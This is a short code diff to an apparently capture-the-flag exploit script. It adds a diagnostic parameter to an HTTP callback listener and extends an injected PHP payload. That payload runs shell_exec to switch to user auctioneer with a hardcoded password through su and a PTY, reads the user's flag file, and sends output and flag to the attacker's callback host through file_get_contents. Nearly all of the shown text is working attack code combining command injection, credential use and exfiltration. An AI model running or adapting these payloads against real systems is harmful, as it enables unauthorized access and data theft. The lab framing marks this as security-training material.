@@ -40,6 +40,8 @@ class Callback(http.server.BaseHTTPRequestHandler):
         values = urllib.parse.parse_qs(urllib.parse.urlsplit(self.path).query)
         if "flag" in values:
             received[values["flag"][0].strip()] = True
+        if "diag" in values:
+            print("USER_STAGE_DIAG: " + repr(values["diag"][0][:450]), flush=True)
         self.send_response(200)
         self.end_headers()
         self.wfile.write(b"ok")
@@ -139,6 +141,8 @@ assert_callback("web")
 print("[3/4] Use a PTY-backed su transition and read auctioneer's Flag 03", flush=True)
 user_rule = (
     '$o=shell_exec("echo \'midnight1\' | script -qec \'su -s /bin/sh auctioneer -c \\"cat /home/auctioneer/user.txt\\"\' /dev/null");'
+    '$dbg=preg_replace("/TTP\\\\{[^}]+\\\\}/", "[redacted]", (string)$o);'
+    'file_get_contents("' + CALLBACK + '?diag=".urlencode(substr($dbg,0,450)));'
     'preg_match(\'/TTP\\{[a-z2-7]{16}\\}/\', $o, $m);'
     'if(isset($m[0])) file_get_contents(\'' + CALLBACK + '?flag=\'.urlencode($m[0]));'
     'return true;'
